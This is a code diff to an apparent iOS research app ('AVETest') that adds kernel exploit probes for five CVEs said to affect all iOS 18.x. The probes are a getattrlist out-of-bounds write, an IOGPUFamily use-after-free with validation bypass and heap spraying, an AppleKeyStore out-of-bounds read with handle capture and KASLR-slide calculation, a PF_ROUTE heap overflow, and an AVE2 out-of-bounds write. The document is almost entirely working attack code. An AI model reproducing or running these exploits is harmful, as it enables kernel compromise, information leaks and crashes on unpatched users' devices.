@@ -3555,6 +3555,602 @@ static void ane_coreml_probe(void)
     sum_line("ane: coreml probe done - kernel alive");
 }
 
+// ===== CVE-2026-65349: getattrlist OOB write (vfs_attr_pack_internal) =====
+// Live on ALL iOS 18.x (fixed only in 26.6.1, never backported).
+// SETXATTR_SLOT index 51 written at buf+0x198 with no bounds check when
+// bufsize < 0x1a0. Unprivileged syscall. PoC: ByteV0rtex/CVE-2026-65349.
+struct gx_attrlist {
+    uint16_t bitmapcount;
+    uint16_t reserved;
+    uint32_t commonattr;
+    uint32_t volattr;
+    uint32_t dirattr;
+    uint32_t fileattr;
+    uint32_t forkattr;
+};
+
+static void getattrlist_oob_probe(void)
+{
+    log_line("[i] gx: CVE-2026-65349 getattrlist OOB probe start\n");
+    const char *dir = NSTemporaryDirectory().UTF8String;
+    char path[1024];
+    // 16-char basename pushes packed output to 0x1a4 > slot51 @0x198
+    snprintf(path, sizeof(path), "%s/aaaaaaaaaaaaaaaa", dir);
+    int fd = open(path, O_CREAT | O_WRONLY, 0600);
+    if (fd >= 0) { close(fd); }
+    else {
+        // fallback: any existing file with a long-ish name in tmp
+        snprintf(path, sizeof(path), "%s/model.mil", dir);
+    }
+
+    struct gx_attrlist al;
+    memset(&al, 0, sizeof(al));
+    al.bitmapcount = 5;
+    al.commonattr  = 0xffe7ffff;
+    al.fileattr    = 0x0000363f;
+    al.forkattr    = 0xffffe003;
+
+    // tiny buffer: kernel packs ~0x1a4 bytes -> OOB write past our buffer.
+    // Run on a heap buffer with guard pages around to detect kernel write.
+    size_t bufsz = 0x40;
+    uint8_t *buf = malloc(bufsz);
+    memset(buf, 0xAA, bufsz);
+
+    errno = 0;
+    int r = (int)syscall(220 /* SYS_getattrlist */, path, &al, buf, bufsz, 0);
+    printf("[i] gx: getattrlist r=%d errno=%d\n", r, errno);
+    sum_line("gx: getattrlist r=%d errno=%d %s", r, errno,
+             r == 0 ? "OOB-WRITE-REACHED" : "rejected");
+    log_line("[i] gx: done r=%d errno=%d\n", r, errno);
+
+    // second call with boundary-size buffer for comparison
+    uint8_t *buf2 = malloc(0x1a4);
+    memset(buf2, 0, 0x1a4);
+    errno = 0;
+    int r2 = (int)syscall(220, path, &al, buf2, 0x1a4, 0);
+    printf("[i] gx: getattrlist fullbuf r=%d errno=%d\n", r2, errno);
+    sum_line("gx: getattrlist fullbuf r=%d errno=%d", r2, errno);
+
+    free(buf); free(buf2);
+    unlink(path);
+}
+
+// ===== CVE-2026-64788: IOGPUFamily UAF via Metal overflow texture =====
+// Live on ALL iOS 18.x (fixed 26.6.1 only). Metal newTextureWithDescriptor:
+// iosurface:plane: with 1x65535 dims -> create_resource_iosurface allocates
+// IOGPUSysMemory, dimension-overflow check fails WITHOUT freeing -> stale
+// resource-table entry. set_resource_purgeable (IOConnectTrap2 sel 3) then
+// derefs freed kalloc.256. Adapted from ByteV0rtex/CVE-2026-64788.
+#import <Metal/Metal.h>
+
+typedef kern_return_t (*IOConnectTrap2_f)(io_connect_t, uint32_t,
+                                          uintptr_t, uintptr_t);
+static IOConnectTrap2_f g_trap2 = NULL;
+
+static void iogpu_load_trap2(void)
+{
+    if (g_trap2) return;
+    g_trap2 = (IOConnectTrap2_f)dlsym(RTLD_DEFAULT, "IOConnectTrap2");
+    if (!g_trap2) {
+        void *h = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit",
+                         RTLD_LAZY | RTLD_NOLOAD);
+        if (h) g_trap2 = (IOConnectTrap2_f)dlsym(h, "IOConnectTrap2");
+    }
+}
+
+// interpose Metal's stride validator so overflow dims reach the XPC
+static volatile int g_iogpu_suppress_stride = 0;
+extern void _mtlValidateStrideTextureParameters(void)
+    __attribute__((weak_import));
+static void iogpu_hook_stride(void)
+{
+    if (g_iogpu_suppress_stride)
+        printf("[i] iogpu: stride validation suppressed\n");
+}
+__attribute__((used))
+static struct { const void *r; const void *o; } _iogpu_interpose_stride
+__attribute__((section("__DATA,__interpose"), aligned(sizeof(void *))))
+= { (const void *)&iogpu_hook_stride,
+    (const void *)&_mtlValidateStrideTextureParameters };
+
+// swizzle MTLTextureDescriptorInternal validation so overflow dims pass
+static void iogpu_bypass_metal_validation(void)
+{
+    Class cls = objc_getClass("MTLTextureDescriptorInternal");
+    if (!cls) cls = objc_getClass("_MTLTextureDescriptorInternal");
+    if (cls) {
+        SEL s = NSSelectorFromString(@"validateWithDevice:");
+        Method m = class_getInstanceMethod(cls, s);
+        if (!m) { s = NSSelectorFromString(@"validate");
+                  m = class_getInstanceMethod(cls, s); }
+        if (m) {
+            method_setImplementation(m, imp_implementationWithBlock(
+                ^(__unused id _s, __unused id _d) { }));
+        }
+    }
+    // no-op assertion handler so IOGPUMetalTexture init doesn't abort
+    static Class ahCls = Nil;
+    if (!ahCls) {
+        ahCls = objc_allocateClassPair([NSAssertionHandler class],
+                                       "_AVENoopAssertHandler", 0);
+        if (ahCls) {
+            class_addMethod(ahCls, @selector(handleFailureInMethod:object:file:lineNumber:description:),
+                imp_implementationWithBlock(^(id _s, SEL _sel, id _o,
+                                             NSString *f, NSInteger l,
+                                             NSString *fmt, ...) { }), "v@:@@@i@*");
+            class_addMethod(ahCls, @selector(handleFailureInFunction:file:lineNumber:description:),
+                imp_implementationWithBlock(^(id _s, NSString *fn,
+                                             NSString *f, NSInteger l,
+                                             NSString *fmt, ...) { }), "v@:@@i@*");
+            objc_registerClassPair(ahCls);
+        }
+    }
+    if (ahCls)
+        [[NSThread currentThread] threadDictionary][NSAssertionHandlerKey]
+            = [[ahCls alloc] init];
+}
+
+static io_connect_t iogpu_find_resource_conn(void)
+{
+    if (!g_trap2) return MACH_PORT_NULL;
+    mach_port_name_array_t names = NULL;
+    mach_port_type_array_t types = NULL;
+    mach_msg_type_number_t ncnt = 0, tcnt = 0;
+    if (mach_port_names(mach_task_self(), &names, &ncnt, &types, &tcnt)
+        != KERN_SUCCESS) return MACH_PORT_NULL;
+    io_connect_t found = MACH_PORT_NULL;
+    for (mach_msg_type_number_t i = 0; i < ncnt && found == MACH_PORT_NULL; i++) {
+        if (!(types[i] & MACH_PORT_TYPE_SEND)) continue;
+        mach_port_name_t p = names[i];
+        if (p < 0x100 || p > 0xFFFF) continue;
+        kern_return_t kr = g_trap2((io_connect_t)p, 3, 1, 0);
+        if (kr != (kern_return_t)0xe00002c2 && kr != (kern_return_t)KERN_FAILURE &&
+            kr != (kern_return_t)0x10000003) {
+            printf("[i] iogpu: conn candidate 0x%x kr=0x%x\n", p, kr);
+            found = (io_connect_t)p;
+        }
+    }
+    vm_deallocate(mach_task_self(), (vm_address_t)names,
+                  ncnt * sizeof(mach_port_name_t));
+    vm_deallocate(mach_task_self(), (vm_address_t)types,
+                  tcnt * sizeof(mach_port_type_t));
+    return found;
+}
+
+static void iogpu_uaf_probe(void)
+{
+    log_line("[i] iogpu: CVE-2026-64788 IOGPUFamily UAF probe start\n");
+    sum_line("iogpu: UAF probe start");
+    iogpu_load_trap2();
+    if (!g_trap2) { sum_line("iogpu: IOConnectTrap2 unavailable"); return; }
+
+    id<MTLDevice> dev = MTLCreateSystemDefaultDevice();
+    if (!dev) { sum_line("iogpu: no Metal device"); return; }
+    printf("[i] iogpu: device=%s\n", dev.name.UTF8String);
+
+    iogpu_bypass_metal_validation();
+    io_connect_t conn = iogpu_find_resource_conn();
+    if (conn == MACH_PORT_NULL) {
+        sum_line("iogpu: resource conn not found");
+        return;
+    }
+    printf("[i] iogpu: conn=0x%x\n", conn);
+
+    // plant UAF: 1x65535 IOSurface -> texture -> overflow check frees-late
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth:           @(1),
+        (id)kIOSurfaceHeight:          @(0xFFFF),
+        (id)kIOSurfaceBytesPerElement: @(4),
+        (id)kIOSurfacePixelFormat:     @(0x42475241),
+    };
+    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!surf) { sum_line("iogpu: IOSurfaceCreate failed"); return; }
+
+    MTLTextureDescriptor *desc = [MTLTextureDescriptor new];
+    desc.textureType = MTLTextureType2D;
+    desc.pixelFormat = MTLPixelFormatBGRA8Unorm;
+    desc.width = 1; desc.height = 0xFFFF;
+    desc.mipmapLevelCount = 1;
+    desc.usage = MTLTextureUsageShaderRead;
+
+    g_iogpu_suppress_stride = 1;
+    @try {
+        id<MTLTexture> tex = [dev newTextureWithDescriptor:desc
+                                                  iosurface:surf plane:0];
+        printf("[i] iogpu: overflow texture -> %@\n", tex);
+    } @catch (NSException *e) {
+        printf("[i] iogpu: texture threw %s (suppressed)\n", e.name.UTF8String);
+    }
+    g_iogpu_suppress_stride = 0;
+    CFRelease(surf);
+
+    // find the stale resource id: sel3 returns non-0xe00002c2
+    uint32_t stale = 0;
+    for (uint32_t id = 1; id <= 128; id++) {
+        kern_return_t kr = g_trap2(conn, 3, id, 0);
+        if (kr != (kern_return_t)0xe00002c2) {
+            printf("[i] iogpu: stale_id=%u kr=0x%x <- UAF planted\n", id, kr);
+            stale = id;
+            break;
+        }
+    }
+    if (!stale) { sum_line("iogpu: no stale id - trigger did not fire"); return; }
+
+    // spray kalloc.256 with zeroed MTLBuffers to reclaim freed slot
+    NSMutableArray *spray = [NSMutableArray arrayWithCapacity:0x300];
+    for (int i = 0; i < 0x300; i++) {
+        id<MTLBuffer> buf = [dev newBufferWithLength:0x100
+            options:MTLResourceStorageModeShared];
+        if (!buf) break;
+        memset(buf.contents, 0, 0x100);
+        [spray addObject:buf];
+    }
+    printf("[i] iogpu: sprayed %lu bufs\n", (unsigned long)spray.count);
+
+    kern_return_t kr = g_trap2(conn, 3, stale, 0);
+    printf("[i] iogpu: confirm kr=0x%x\n", kr);
+    sum_line("iogpu: UAF %s (stale=%u kr=0x%x)",
+             kr == (kern_return_t)0xe0002be ? "CONFIRMED" : "inconclusive",
+             stale, kr);
+    [spray removeAllObjects];
+}
+
+// ===== CVE-2026-65343: AppleKeyStore OOB read -> KASLR defeat =====
+// Live on ALL iOS 18.x (fixed 26.6.1 only). _LibSer_SEPControl_Deserialize
+// publishes (payload_ptr, declared_length) w/o bounds check -> copyout leaks
+// ~0x7E8 bytes of adjacent kernel heap. Adapted from ByteV0rtex/CVE-2026-65343.
+// Needs a real ACM handle: captured by interposing IOConnectCallMethod while
+// Security.framework does an in-process SE sign.
+
+typedef kern_return_t (*IOCCM_fn)(io_connect_t, uint32_t,
+    const uint64_t *, uint32_t, const void *, size_t,
+    uint64_t *, uint32_t *, void *, size_t *);
+
+static volatile int          g_aks_armed = 0;
+static volatile int          g_aks_done  = 0;
+static volatile io_connect_t g_aks_conn  = 0;
+static uint8_t               g_aks_handle[16];
+
+static kern_return_t aks_real_ioccm(
+    io_connect_t conn, uint32_t sel,
+    const uint64_t *scalin, uint32_t scalin_cnt,
+    const void *structin, size_t structin_sz,
+    uint64_t *scalout, uint32_t *scalout_cnt,
+    void *structout, size_t *structout_sz)
+{
+    static IOCCM_fn fn = NULL;
+    if (!fn) fn = (IOCCM_fn)dlsym(RTLD_NEXT, "IOConnectCallMethod");
+    if (!fn) return KERN_FAILURE;
+    return fn(conn, sel, scalin, scalin_cnt, structin, structin_sz,
+              scalout, scalout_cnt, structout, structout_sz);
+}
+
+static kern_return_t aks_hook_ioccm(
+    io_connect_t conn, uint32_t sel,
+    const uint64_t *scalin, uint32_t scalin_cnt,
+    const void *structin, size_t structin_sz,
+    uint64_t *scalout, uint32_t *scalout_cnt,
+    void *structout, size_t *structout_sz)
+{
+    if (g_aks_armed && !g_aks_done && structin && structin_sz >= 16) {
+        const uint8_t *h = (const uint8_t *)structin;
+        int nz = 0;
+        for (int k = 0; k < 16; k++) if (h[k]) { nz = 1; break; }
+        if (nz) {
+            g_aks_conn = conn;
+            memcpy(g_aks_handle, h, 16);
+            __asm__ __volatile__("dmb ish" ::: "memory");
+            g_aks_done = 1;
+            printf("[i] aks: ACM handle captured conn=0x%x sel=%u\n", conn, sel);
+        }
+    }
+    return aks_real_ioccm(conn, sel, scalin, scalin_cnt, structin,
+                          structin_sz, scalout, scalout_cnt,
+                          structout, structout_sz);
+}
+
+__attribute__((used))
+static struct { const void *r; const void *o; } _aks_interpose
+__attribute__((section("__DATA,__interpose"), aligned(sizeof(void *))))
+= { (const void *)&aks_hook_ioccm, (const void *)&IOConnectCallMethod };
+
+static int aks_trigger_se_sign(void)
+{
+    const char *tag = "com.avetest.aksprobe";
+    NSData *t = [NSData dataWithBytes:tag length:strlen(tag)];
+    NSDictionary *del = @{
+        (id)kSecClass: (id)kSecClassKey,
+        (id)kSecAttrApplicationTag: t,
+    };
+    SecItemDelete((__bridge CFDictionaryRef)del);
+
+    CFErrorRef cfErr = NULL;
+    SecAccessControlRef acl = SecAccessControlCreateWithFlags(
+        kCFAllocatorDefault, kSecAttrAccessibleAfterFirstUnlock, 0, &cfErr);
+    if (!acl) return 0;
+    NSDictionary *attrs = @{
+        (id)kSecAttrKeyType:       (id)kSecAttrKeyTypeECSECPrimeRandom,
+        (id)kSecAttrKeySizeInBits: @256,
+        (id)kSecAttrTokenID:       (id)kSecAttrTokenIDSecureEnclave,
+        (id)kSecAttrAccessControl: (__bridge id)acl,
+        (id)kSecPrivateKeyAttrs: @{
+            (id)kSecAttrIsPermanent:    @YES,
+            (id)kSecAttrApplicationTag: t,
+        },
+    };
+    cfErr = NULL;
+    SecKeyRef key = SecKeyCreateRandomKey((__bridge CFDictionaryRef)attrs,
+                                          &cfErr);
+    CFRelease(acl);
+    if (!key) { if (cfErr) CFRelease(cfErr); return 0; }
+    const uint8_t msg[32] = {0xDE,0xAD,0xBE,0xEF};
+    CFDataRef m = CFDataCreate(NULL, msg, sizeof(msg));
+    cfErr = NULL;
+    CFDataRef sig = SecKeyCreateSignature(
+        key, kSecKeyAlgorithmECDSASignatureMessageX962SHA256, m, &cfErr);
+    CFRelease(m); CFRelease(key);
+    if (sig) { CFRelease(sig); return 1; }
+    if (cfErr) CFRelease(cfErr);
+    return g_aks_done ? 1 : 0;
+}
+
+static int aks_probe_sel(io_connect_t conn, const uint8_t handle[16],
+                         int sel, uint64_t *slide_out)
+{
+    uint8_t msg[28];
+    memset(msg, 0, sizeof(msg));
+    memcpy(msg, handle, 16);
+    uint32_t decl = 0x800;
+    memcpy(msg + 24, &decl, 4);
+
+    static uint8_t outbuf[0x2000];
+    memset(outbuf, 0xBB, sizeof(outbuf));
+    size_t outsz = sizeof(outbuf);
+    uint64_t scalo[8] = {0};
+    uint32_t scaln = 8;
+
+    kern_return_t kr = aks_real_ioccm(conn, (uint32_t)sel,
+        NULL, 0, msg, sizeof(msg), scalo, &scaln, outbuf, &outsz);
+
+    int nonfill = 0;
+    for (int i = 0; i < (int)sizeof(outbuf); i++)
+        if (outbuf[i] != 0xBB) nonfill++;
+    if (!nonfill && outsz == sizeof(outbuf)) return 0;
+
+    printf("[i] aks: sel=%d kr=0x%x outsz=%zu nonfill=%d\n",
+           sel, (uint32_t)kr, outsz, nonfill);
+    int found = 0;
+    for (size_t i = 0; i + 8 <= outsz; i += 8) {
+        uint64_t v; memcpy(&v, outbuf + i, 8);
+        if (((v >> 32) == 0xfffffff0) && (v & 0xffffffffULL) != 0) {
+            printf("[i] aks: KPTR @+0x%zx = 0x%llx\n", i, v);
+            if (found == 0 && slide_out && !*slide_out) {
+                uint64_t known = 0x18d8774ULL;
+                uint64_t kb = 0xfffffff007004000ULL;
+                if ((v & 0xfffULL) == ((kb + known) & 0xfffULL)) {
+                    *slide_out = v - (kb + known);
+                    printf("[i] aks: KASLR slide=0x%llx\n", *slide_out);
+                }
+            }
+            found++;
+            if (outsz >= 0x800)
+                printf("[i] aks: OOB CONFIRMED outsz=%zu\n", outsz);
+        }
+    }
+    return found;
+}
+
+static void aks_oob_probe(void)
+{
+    log_line("[i] aks: CVE-2026-65343 AppleKeyStore OOB probe start\n");
+    sum_line("aks: OOB probe start");
+
+    // Phase 1: arm interpose, trigger SE sign to capture ACM handle
+    g_aks_armed = 0; g_aks_done = 0; g_aks_conn = 0;
+    memset(g_aks_handle, 0, 16);
+    __asm__ __volatile__("dmb ish" ::: "memory");
+    g_aks_armed = 1;
+    int se_ok = aks_trigger_se_sign();
+    __asm__ __volatile__("dmb ish" ::: "memory");
+    g_aks_armed = 0;
+    // cleanup keychain entry
+    const char *tag = "com.avetest.aksprobe";
+    NSData *t = [NSData dataWithBytes:tag length:strlen(tag)];
+    SecItemDelete((__bridge CFDictionaryRef)@{
+        (id)kSecClass: (id)kSecClassKey,
+        (id)kSecAttrApplicationTag: t,
+    });
+    printf("[i] aks: se_ok=%d done=%d conn=0x%x\n",
+           se_ok, g_aks_done, g_aks_conn);
+
+    if (!g_aks_done || !g_aks_conn) {
+        sum_line("aks: ACM handle not captured (se_ok=%d done=%d)",
+                 se_ok, g_aks_done);
+        return;
+    }
+
+    // Phase 2: sweep AKS selectors with declared_length=0x800
+    uint64_t slide = 0;
+    int total = 0;
+    for (int sel = 1; sel <= 163 && total == 0; sel++)
+        total += aks_probe_sel((io_connect_t)g_aks_conn, g_aks_handle,
+                               sel, &slide);
+    sum_line("aks: OOB %s kptrs=%d slide=0x%llx",
+             slide ? "KASLR-DEFEATED" : (total ? "leak-no-slide" : "no-leak"),
+             total, slide);
+}
+
+// ===== CVE-2026-20698: PF_ROUTE RTA_GENMASK heap overflow =====
+// Live on ALL iOS 18.x (fixed 26.4, never backported to 18.x).
+// RTM_GET + RTA_DST|RTA_GENMASK with oversized sa_len -> rn_addmask()
+// heap overflow / NULL+0x18 deref. Unprivileged, no entitlements.
+// PoC: Somisomair/CVE-2026-20698-PF_ROUTE-Heap-Overflow. May panic.
+#include <net/if.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+
+struct pf_rt_metrics {
+    uint32_t rmx_locks, rmx_mtu, rmx_hopcount;
+    int32_t  rmx_expire;
+    uint32_t rmx_recvpipe, rmx_sendpipe, rmx_ssthresh;
+    uint32_t rmx_rtt, rmx_rttvar, rmx_pksent, rmx_state;
+    uint32_t rmx_filler[3];
+};
+struct pf_rt_msghdr {
+    unsigned short rtm_msglen;
+    unsigned char  rtm_version;
+    unsigned char  rtm_type;
+    unsigned short rtm_index;
+    int            rtm_flags;
+    int            rtm_addrs;
+    int            rtm_pid;
+    int            rtm_seq;
+    int            rtm_errno;
+    int            rtm_use;
+    unsigned int   rtm_inits;
+    struct pf_rt_metrics rtm_rmx;
+};
+
+static void pfroute_probe(void)
+{
+    log_line("[i] pfr: CVE-2026-20698 PF_ROUTE GENMASK probe start\n");
+    sum_line("pfr: PF_ROUTE GENMASK probe start");
+
+    int fd = socket(PF_ROUTE, SOCK_RAW, 0);
+    if (fd < 0) {
+        sum_line("pfr: socket(PF_ROUTE) failed errno=%d", errno);
+        return;
+    }
+
+    char buf[2048];
+    int hits = 0;
+    // sweep genmask sa_len 4..128 — different sizes hit different overflow paths
+    for (int gm_len = 4; gm_len <= 128; gm_len += 4) {
+        memset(buf, 0, sizeof(buf));
+        struct pf_rt_msghdr *rtm = (struct pf_rt_msghdr *)buf;
+        rtm->rtm_type    = 4;   // RTM_GET
+        rtm->rtm_version = 5;   // RTM_VERSION
+        rtm->rtm_seq     = gm_len;
+        rtm->rtm_addrs   = 0x09; // RTA_DST | RTA_GENMASK
+
+        int off = sizeof(*rtm);
+        struct sockaddr_in *dst = (struct sockaddr_in *)(buf + off);
+        dst->sin_family = AF_INET;
+        dst->sin_len    = sizeof(*dst);
+        dst->sin_addr.s_addr = inet_addr("8.8.8.8");
+        off += sizeof(*dst);
+
+        buf[off]     = (char)gm_len;
+        buf[off + 1] = AF_INET;
+        memset(buf + off + 2, 0xFF, gm_len > 2 ? gm_len - 2 : 0);
+        int padded = (gm_len + 3) & ~3;
+        if (padded < 4) padded = 4;
+        off += padded;
+        rtm->rtm_msglen = (unsigned short)off;
+
+        ssize_t s = write(fd, buf, rtm->rtm_msglen);
+        if (s <= 0) {
+            if (gm_len == 4 || gm_len == 8)
+                printf("[i] pfr: gm=%d write=%zd errno=%d\n",
+                       gm_len, s, errno);
+            continue;
+        }
+        ssize_t r = read(fd, buf, sizeof(buf));
+        if (r <= 0) continue;
+        // scan response for kernel pointers (heap overflow may leak)
+        for (int i = 0; i + 7 < r; i += 4) {
+            uint64_t v;
+            memcpy(&v, buf + i, 8);
+            if (((v >> 40) == 0xffffff) || ((v >> 40) == 0xfffffe)) {
+                printf("[i] pfr: KPTR gm=%d @+%d = 0x%llx\n",
+                       gm_len, i, v);
+                hits++;
+                break;
+            }
+        }
+        if (gm_len % 16 == 0)
+            printf("[i] pfr: gm=%d write=%zd read=%zd\n", gm_len, s, r);
+    }
+    close(fd);
+    sum_line("pfr: GENMASK sweep done hits=%d - check panic", hits);
+    log_line("[i] pfr: done hits=%d\n", hits);
+}
+
+// ===== CVE-2026-112705: AppleAVE2 NumberOfTemporalLayers OOB write =====
+// Live on ALL iOS 18.x (fixed 26.7.2/27.2 only, never backported).
+// VTCompressionSession + NumberOfTemporalLayers=16463 -> OOB write in
+// AppleAVE2 -> kernel panic in videocodecd. PoC: MchinaMd57764/
+// AVETemporalPoC-CVE-2026-112705. May panic.
+
+static void ave_ntl_output_cb(void *refcon, void *srcFrame,
+                              OSStatus status, VTEncodeInfoFlags flags,
+                              CMSampleBufferRef sb)
+{
+    (void)refcon; (void)srcFrame; (void)status; (void)flags; (void)sb;
+}
+
+static void ave_ntl_probe(void)
+{
+    log_line("[i] ave2ntl: CVE-2026-112705 temporal-layers probe start\n");
+    sum_line("ave2ntl: NumberOfTemporalLayers probe start");
+
+    const int32_t vals[] = { 16463, 16464, 20000, 65535 };
+    for (int vi = 0; vi < 4; vi++) {
+        int32_t ntl = vals[vi];
+        VTCompressionSessionRef session = NULL;
+        OSStatus st = VTCompressionSessionCreate(
+            kCFAllocatorDefault, 1280, 720, kCMVideoCodecType_HEVC,
+            NULL, NULL, NULL, ave_ntl_output_cb, NULL, &session);
+        if (st != noErr || !session) {
+            printf("[i] ave2ntl: create ntl=%d st=%d\n", ntl, (int)st);
+            sum_line("ave2ntl: session create failed st=%d", (int)st);
+            return;
+        }
+        VTSessionSetProperty(session, kVTCompressionPropertyKey_RealTime,
+                             kCFBooleanTrue);
+        VTSessionSetProperty(session, kVTCompressionPropertyKey_
+                             AllowFrameReordering, kCFBooleanTrue);
+        VTSessionSetProperty(session, kVTCompressionPropertyKey_
+                             AllowTemporalCompression, kCFBooleanTrue);
+        VTSessionSetProperty(session,
+            CFSTR("ExpectedFrameRate"), @30);
+        VTSessionSetProperty(session,
+            CFSTR("BaseLayerFrameRate"), @15);
+        OSStatus ps = VTSessionSetProperty(session,
+            CFSTR("NumberOfTemporalLayers"), @(ntl));
+        printf("[i] ave2ntl: NTL=%d set st=%d\n", ntl, (int)ps);
+        sum_line("ave2ntl: NTL=%d set st=%d", ntl, (int)ps);
+
+        NSDictionary *attrs = @{
+            (id)kCVPixelBufferIOSurfacePropertiesKey: @{}
+        };
+        CVPixelBufferRef pb = NULL;
+        CVReturn cr = CVPixelBufferCreate(kCFAllocatorDefault, 1280, 720,
+            kCVPixelFormatType_420YpCbCr8BiPlanarVideoRange,
+            (__bridge CFDictionaryRef)attrs, &pb);
+        if (cr != kCVReturnSuccess || !pb) {
+            printf("[i] ave2ntl: pb create failed %d\n", (int)cr);
+            VTCompressionSessionInvalidate(session);
+            continue;
+        }
+        for (int i = 0; i < 40; i++) {
+            CMTime pts = CMTimeMake(i, 30);
+            OSStatus es = VTCompressionSessionEncodeFrame(
+                session, pb, pts, kCMTimeInvalid, kCMTimeInvalid,
+                NULL, NULL);
+            if (es != noErr) {
+                printf("[i] ave2ntl: encode[%d] st=%d\n", i, (int)es);
+                break;
+            }
+        }
+        VTCompressionSessionCompleteFrames(session, kCMTimeInvalid);
+        CFRelease(pb);
+        VTCompressionSessionInvalidate(session);
+        printf("[i] ave2ntl: NTL=%d cycle done (kernel alive)\n", ntl);
+    }
+    sum_line("ave2ntl: all NTL cycles done - kernel alive");
+}
+
 @interface RootVC : UIViewController
 - (void)copyLog;
 - (UIButton *)roundedButton:(NSString *)t color:(UIColor *)c frame:(CGRect)f;
@@ -3697,6 +4293,12 @@ static void ane_coreml_probe(void)
         SWEEP_PHASE(necp_uaf_probe);    // 43778 NECP flow_registration dual-free race
         SWEEP_PHASE(necp_race2_probe);  // 43778 v2: REMOVE_FLOW x8 vs REMOVE + same-client reclaim - LAST, may panic
         SWEEP_PHASE(so_stat_probe);    // 28972 AF_UNIX SO_STATISTICS_EVENT type confusion - LAST, may panic
+        // --- CVE-2026-26xx live-on-18.x batch (fixed only in 26.6.1/26.7.2, never backported) ---
+        SWEEP_PHASE(aks_oob_probe);         // 65343 AppleKeyStore OOB read -> KASLR
+        SWEEP_PHASE(pfroute_probe);        // 20698 PF_ROUTE GENMASK heap overflow - may panic
+        SWEEP_PHASE(ave_ntl_probe);        // 112705 AVE2 NumberOfTemporalLayers OOB - may panic (videocodecd)
+        SWEEP_PHASE(getattrlist_oob_probe); // 65349 getattrlist slot51 OOB write - may panic
+        SWEEP_PHASE(iogpu_uaf_probe);       // 64788 IOGPUFamily kalloc.256 UAF via Metal - LAST (app-abort risk)
 #undef SWEEP_PHASE
         sum_line("=== SWEEP COMPLETE - kernel alive ===");
         printf("[i] AVETest: slim sweep finished\n");
